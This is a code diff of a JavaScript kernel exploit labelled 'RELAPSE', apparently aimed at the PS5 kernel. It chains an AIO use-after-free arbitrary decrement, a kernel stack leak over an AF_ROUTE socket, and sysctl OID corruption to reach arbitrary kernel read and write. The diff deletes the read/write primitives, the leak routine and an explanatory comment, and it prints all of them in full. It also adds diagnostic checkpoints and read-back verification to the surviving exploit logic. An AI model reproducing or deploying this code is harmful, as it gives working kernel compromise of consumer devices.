@@ -96,80 +96,6 @@ function process_aio(op, ids, offset = 0, count = ids.length - offset) {
   }
 }
 
-function sysctl_read(mib) {
-  const out = new Uint32Array(1);
-  const len = new Uint32Array([out.byteLength]);
-
-  if (fn.sysctl.invoke(mib.buffer.data(), mib.length, out.buffer.data(), len.buffer.data(), 0, 0) === -1) {
-    throw new SyscallError('Unable to sysctl !!');
-  }
-
-  if (len[0] !== out.byteLength) {
-    throw new Error(`sysctl read mismatch, expected ${out.byteLength} got ${len[0]} !!`);
-  }
-
-  return out[0];
-}
-
-function sysctl_write(mib, value) {
-  const input = new Uint32Array([value]);
-
-  if (fn.sysctl.invoke(mib.buffer.data(), mib.length, 0, 0, input.buffer.data(), input.byteLength) === -1) {
-    throw new SyscallError('Unable to sysctl write !!');
-  }
-}
-
-// restricted to kernel .data due to having control over lower 32bit part of victim oid_arg1
-function kread32(lo) {
-  if (lo === 0) {
-    throw new Error('Empty addr !!');
-  }
-
-  sysctl_write(cpus_mib, lo);
-  return sysctl_read(maxcpus_mib);
-}
-
-// restricted to kernel .data due to having control over lower 32bit part of victim oid_arg1
-function kwrite32(lo, value) {
-  if (lo === 0) {
-    throw new Error('Empty addr !!');
-  }
-
-  sysctl_write(cpus_mib, lo);
-  sysctl_write(maxcpus_mib, value);
-}
-
-// uses 2 masters to control upper and lower part of victim oid_arg1 and achieve arbitrary read
-function kread64(addr) {
-  if (addr.eq(0)) {
-    throw new Error('Empty addr !!');
-  }
-
-  sysctl_write(topology_mib, addr.hi);
-
-  sysctl_write(cpus_mib, addr.lo);
-  const lo = sysctl_read(maxcpus_mib);
-
-  sysctl_write(cpus_mib, addr.lo + 4);
-  const hi = sysctl_read(maxcpus_mib);
-
-  return new BInt(hi, lo);
-}
-
-// uses 2 masters to control upper and lower part of victim oid_arg1 and achieve arbitrary write
-function kwrite64(addr, value) {
-  if (addr.eq(0)) {
-    throw new Error('Empty addr !!');
-  }
-
-  sysctl_write(topology_mib, addr.hi);
-
-  sysctl_write(cpus_mib, addr.lo);
-  sysctl_write(maxcpus_mib, value.lo);
-
-  sysctl_write(cpus_mib, addr.lo + 4);
-  sysctl_write(maxcpus_mib, value.hi);
-}
 
 /*
   initiate a new aio read request and wait using AIO_WAIT_DEFAULT wait mode, this causes an AIO MWait mutex to be allocated and used across all entries's aio_batch that are to be waited
@@ -182,6 +108,10 @@ function aio_uaf_arb_dec(targets) {
   }
 
   logger.info('Triggering UAF arbitrary decrement on targets started...');
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('RACE_ATTEMPT', `aio_uaf_arb_dec targets=${targets.length}`);
+  }
 
   // the + 2 includes the first entry to keep aio multi requests alive
   // for cleanup later and last entry as it has no aio_waiter
@@ -197,6 +127,9 @@ function aio_uaf_arb_dec(targets) {
 
   msg.msg_iov = msg_iov.addr;
   msg.msg_iovlen = iov_size / iovec.sizeof;
+
+  const appliedTargets = [];
+  const failedTargets = [];
 
   try {
     build_reqs1(num_reqs);
@@ -225,7 +158,57 @@ function aio_uaf_arb_dec(targets) {
       process_aio(AIO_OP_POLL, reqs_ids);
       logger.debug(`status: ${status.hex()}`);
 
-      logger.info(`Achieved decrement on target ${target} !!`);
+      const decrementOk = status[offset - 1] !== SCE_KERNEL_ERROR_ESRCH;
+
+      if (typeof diag !== 'undefined') {
+        diag.race({
+          attempt: offset,
+          total: targets.length,
+          outs: status[offset - 1],
+          tcp_state: 'n/a',
+          won: decrementOk,
+          verified: decrementOk ? 'declared' : 'pending',
+          reason: decrementOk ? 'arb-dec' : 'esrch',
+        });
+      }
+
+      if (decrementOk) {
+        appliedTargets.push(target);
+        logger.info(`Achieved decrement on target ${target} !!`);
+
+        // T-403: verifikasi OID setelah decrement dengan read-back jika target
+        // berada di rentang .data yang dapat dibaca oleh kread32 terbatas.
+        const lo = target.lo;
+        try {
+          if (lo === 0) throw new Error('OID lower address is zero');
+          const readback = kread32(lo);
+          logger.debug(`[oid] readback ${target}: ${readback.hex()}`);
+          if (typeof diag !== 'undefined') {
+            diag.checkpoint('OID_VERIFY', `target=${target} readback=${readback.hex()}`);
+          }
+        } catch (e) {
+          // A decrement without a successful read-back is not accepted as
+          // applied. This forces make_karw() to fail-fast instead of using an
+          // unverified corrupted OID.
+          appliedTargets.pop();
+          failedTargets.push(target);
+          logger.error(`[oid] readback failed for ${target}: ${e.message}`);
+          if (typeof diag !== 'undefined') {
+            diag.race({
+              attempt: offset,
+              total: targets.length,
+              outs: status[offset - 1],
+              tcp_state: 'n/a',
+              won: true,
+              verified: false,
+              reason: 'oid-readback-failed',
+            });
+          }
+        }
+      } else {
+        failedTargets.push(target);
+        logger.error(`Failed decrement on target ${target} !!`);
+      }
     }
 
     uaf_ids.push(...reqs_ids); // cleanup uaf aio_waiter later
@@ -237,11 +220,21 @@ function aio_uaf_arb_dec(targets) {
     mem.bset(msg.addr, msghdr.sizeof, 0);
   }
 
-  logger.info('Triggered UAF arbitrary decrement on targets !!');
+  const ok = failedTargets.length === 0;
+
+  logger.info(
+    `Triggered UAF arbitrary decrement on targets !! ok=${ok} applied=${appliedTargets.length} failed=${failedTargets.length}`,
+  );
+
+  return { ok, appliedTargets, failedTargets };
 }
 
 function init() {
   logger.info('Environment init started...');
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('INIT', 'relapse init');
+  }
 
   pin_to_core(MAIN_CORE);
   set_rtprio(RTP);
@@ -272,44 +265,6 @@ function init() {
   logger.info('Environment init completed !!');
 }
 
-function cleanup() {
-  logger.info('Environment cleanup started...');
-
-  for (const fd of block_ss) {
-    if (!Number.isFinite(fd) || fd === 0) {
-      continue;
-    }
-
-    if (fn.close.invoke(fd) === -1) {
-      throw new SyscallError(`Unable to close fd ${fd} !!`);
-    }
-  }
-
-  if (block_ids.some((v) => v !== 0)) {
-    timeout[0] = 0;
-    wait_mode = AIO_WAIT_AND;
-    process_aio(AIO_OP_WAIT | AIO_OP_DELETE, block_ids);
-  }
-
-  if (uaf_ids.some((v) => v !== 0)) {
-    const ids = new Uint32Array(uaf_ids);
-    process_aio(AIO_OP_CANCEL | AIO_OP_POLL | AIO_OP_DELETE, ids);
-    uaf_ids.fill(0);
-  }
-
-  free_karw_pipe();
-
-  if (reqs1 !== undefined) {
-    mem.free(reqs1.addr);
-  }
-
-  if (msg !== undefined) {
-    mem.free(msg.addr);
-  }
-
-  logger.info('Environment cleanup completed !!');
-}
-
 function setup() {
   logger.info('Environment setup started...');
 
@@ -329,126 +284,12 @@ function setup() {
 }
 
 // use an AF_ROUTE socket to leak kernel stack by bug in route_output that copyout sin_len without validation against sizeof(sockaddr_storage)
-function leak_kaddrs() {
-  logger.info('Leak kernel stack started...');
-
-  const leak_fd = make_socket(AF_ROUTE, SOCK_RAW);
-  logger.debug(`leak_fd: ${leak_fd}`);
-
-  const msg = rtmsg.new();
-
-  msg.rtm.rtm_msglen = rt_msghdr.sizeof;
-  msg.rtm.rtm_version = RTM_VERSION;
-  msg.rtm.rtm_type = RTM_GET;
-  msg.rtm.rtm_addrs = RTA_DST | RTA_AUTHOR;
-  msg.rtm.rtm_seq = 0x1234;
-
-  const dst_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
-  dst_addr.sin_len = DST_LEN;
-  dst_addr.sin_family = AF_INET;
-  dst_addr.sin_addr = 0x0100007f; // 127.0.0.1
-
-  msg.rtm.rtm_msglen += DST_LEN;
-
-  const author_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
-  author_addr.sin_len = AUTHOR_LEN;
-  author_addr.sin_family = AF_INET6;
-
-  msg.rtm.rtm_msglen += AUTHOR_LEN;
-
-  const omsglen = msg.rtm.rtm_msglen;
-
-  if (fn.write.invoke(leak_fd, msg.addr, msg.rtm.rtm_msglen).eq(-1)) {
-    throw new SyscallError(`Unable to write to fd ${leak_fd} !!`);
-  }
-
-  if (fn.read.invoke(leak_fd, msg.addr, msg.rtm.rtm_msglen).eq(-1)) {
-    throw new SyscallError(`Unable to read from fd ${leak_fd} !!`);
-  }
-
-  if (fn.close.invoke(leak_fd) === -1) {
-    throw new SyscallError(`Unable to close fd ${fd} !!`);
-  }
-
-  if (msg.rtm.rtm_msglen === omsglen) {
-    mem.free(msg.addr);
-    throw new Error('Unable to leak kernel stack !!');
-  }
-
-  const offset = msg.rtm.rtm_msglen - rt_msghdr.sizeof - DST_LEN;
-  const size = msg.rtm.rtm_msglen - offset;
-
-  const stack = new ArrayBuffer(size);
-  const view = new DataView(stack);
-
-  mem.copy(stack.data(), msg.addr.add(offset), size);
-  mem.free(msg.addr);
-
-  logger.info('Leaked kernel stack !!');
-
-  const rtmsg2_ret = view.getBInt(0xa8, true);
-  logger.debug(`rtmsg2_ret: ${rtmsg2_ret}`);
-
-  kernel_base = rtmsg2_ret.sub(impl.k_route_output_rtmsg2_ret);
-  logger.info(`kernel base: ${kernel_base}`);
-
-  allproc = kernel_base.add(impl.k_allproc);
-  logger.debug(`allproc: ${allproc}`);
-}
-
-/*
-We use leaked kernel base/addresses and arbitrary decrement to corrupt static sysctl oids that has sysctl_handle_int and oid_arg1
-by corrupting oid_kind BYTE3 so that it has CTLFLAG_WR and CTLFLAG_ANYBODY which allows sysctl write and oid_enabled to allow it
-to be used in userland, this is so that master oid can control oid_arg1 of victim oid and achieve kernel read/write by using sysctl 
-syscall as shown below: 
-
-int
-sysctl_handle_int(SYSCTL_HANDLER_ARGS)
-{
-	int tmpout, error = 0;
-
-	if (arg1)
-		tmpout = *(int *)arg1;
-	else
-		tmpout = arg2;
-	error = SYSCTL_OUT(req, &tmpout, sizeof(int));
-
-	if (error || !req->newptr)
-		return (error);
-
-	if (!arg1)
-		error = EPERM;
-	else
-		error = SYSCTL_IN(req, arg1, sizeof(int));
-	return (error);
-}
-
-this will only allow for restricted kernel read/write into kernel .data since single master can only control lower 4 bytes of oid_arg1
-then we can use existing master/victim to corrupt another sysctl oid as 2nd master that controlles upper part of oid_arg1 which allows
-us to achieve arbitrary kernel read/write
-
-ps5 struct:
-
-struct sysctl_oid {                           // sizeof(sysctl_oid) == 0x60
-	struct sysctl_oid_list oid_children;        // 0x00
-	struct sysctl_oid_list *oid_parent;         // 0x08
-	SLIST_ENTRY(sysctl_oid) oid_link;           // 0x10
-	int		 oid_number;                          // 0x18
-	u_int		 oid_kind;                          // 0x1C
-	void		*oid_arg1;                          // 0x20
-	intmax_t	 oid_arg2;                        // 0x28
-	const char	*oid_name;                      // 0x30
-	int		(*oid_handler)(SYSCTL_HANDLER_ARGS);  // 0x38
-	const char	*oid_fmt;                       // 0x40
-	int		 oid_refcnt;                          // 0x48
-	u_int		 oid_running;                       // 0x4C
-	const char	*oid_descr;                     // 0x50
-  int		 oid_enabled; (guessed)               // 0x58
-	int		 oid_called; (guessed)                // 0x5C
-};
-*/
 function make_karw() {
   logger.info('Initiate restricted kernel RW started...');
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('KARW', 'relapse make_karw start');
+  }
 
   const sysctl___kern_smp_cpus = kernel_base.add(impl.k_sysctl___kern_smp_cpus);
   logger.debug(`sysctl___kern_smp_cpus: ${sysctl___kern_smp_cpus}`);
@@ -466,7 +307,14 @@ function make_karw() {
     sysctl___kern_smp_maxcpus.add(0x1f), // decrement oid_kind BYTE3 by 1, 0x80 becomes 0x7f which has CTLFLAG_WR and CTLFLAG_ANYBODY to allow sysctl write
   ];
 
-  aio_uaf_arb_dec(targets);
+  const decResult = aio_uaf_arb_dec(targets);
+  if (!decResult || !decResult.ok) {
+    const failed = decResult ? decResult.failedTargets.length : -1;
+    const applied = decResult ? decResult.appliedTargets.length : -1;
+    throw new Error(
+      `AIO UAF arbitrary decrement failed; aborting before make_karw (applied=${applied}, failed=${failed})`,
+    );
+  }
 
   const maxcpus_oid_arg1_lo = sysctl_read(cpus_mib); // used later to restore original state after karw
   logger.debug(`maxcpus_oid_arg1_lo: ${maxcpus_oid_arg1_lo.hex()}`);
@@ -512,8 +360,16 @@ function make_karw() {
     p = kread64(p); // p_list.le_next
   }
 
+  if (typeof diag !== 'undefined') {
+    diag.validate_pointer('p', p);
+  }
+
   const p_fd = kread64(p.add(0x48));
   logger.debug(`p_fd: ${p_fd}`);
+
+  if (typeof diag !== 'undefined') {
+    diag.validate_pointer('p_fd', p_fd);
+  }
 
   fdt_ofiles = kread64(p_fd).add(k_filedesc_fdt_ofiles);
   logger.debug(`fdt_ofiles: ${fdt_ofiles}`);
@@ -529,6 +385,14 @@ function make_karw() {
 
   const victim_pipe_f_data = kread64(victim_pipe_fp);
   logger.debug(`victim_pipe_f_data: ${victim_pipe_f_data}`);
+
+  if (typeof diag !== 'undefined') {
+    diag.validate_pointer('fdt_ofiles', fdt_ofiles);
+    diag.validate_pointer('master_pipe_fp', master_pipe_fp);
+    diag.validate_pointer('victim_pipe_fp', victim_pipe_fp);
+    diag.validate_pointer('master_pipe_f_data', master_pipe_f_data);
+    diag.validate_pointer('victim_pipe_f_data', victim_pipe_f_data);
+  }
 
   kwrite64(master_pipe_f_data.add(0x10), victim_pipe_f_data);
 
@@ -555,6 +419,11 @@ function make_karw() {
   kview(sysctl___kern_smp_topology).setInt32(0x24, -1, true);
   kview(sysctl___kern_smp_topology).setUint32(0x58, 0, true);
   kview(sysctl___kern_smp_topology).setUint32(0x5c, 0, true);
+
+  if (typeof diag !== 'undefined') {
+    diag.log_kv(kv);
+    diag.checkpoint('KARW', 'relapse kv ready');
+  }
 }
 
 /* 
@@ -573,6 +442,11 @@ function remove_uaf_waiter_from_aio(ids) {
 
   const p = pfind(fn.getpid.invoke());
   const aio_table = kview(p).getBInt(impl.k_aio_table, true);
+
+  if (!Array.isArray(ids) || ids.length === 0) {
+    logger.info('No UAF waiter to remove from AIO.');
+    return;
+  }
 
   const get_aio_entry = function (id) {
     const bucket_offset = Math.floor((id % 0x2000) / 0x80) * 8;
@@ -608,6 +482,10 @@ function remove_uaf_waiter_from_aio(ids) {
 
 async function exploit_main() {
   logger.info('===RELAPSE===');
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('INIT', 'relapse exploit start');
+  }
 
   try {
     init();
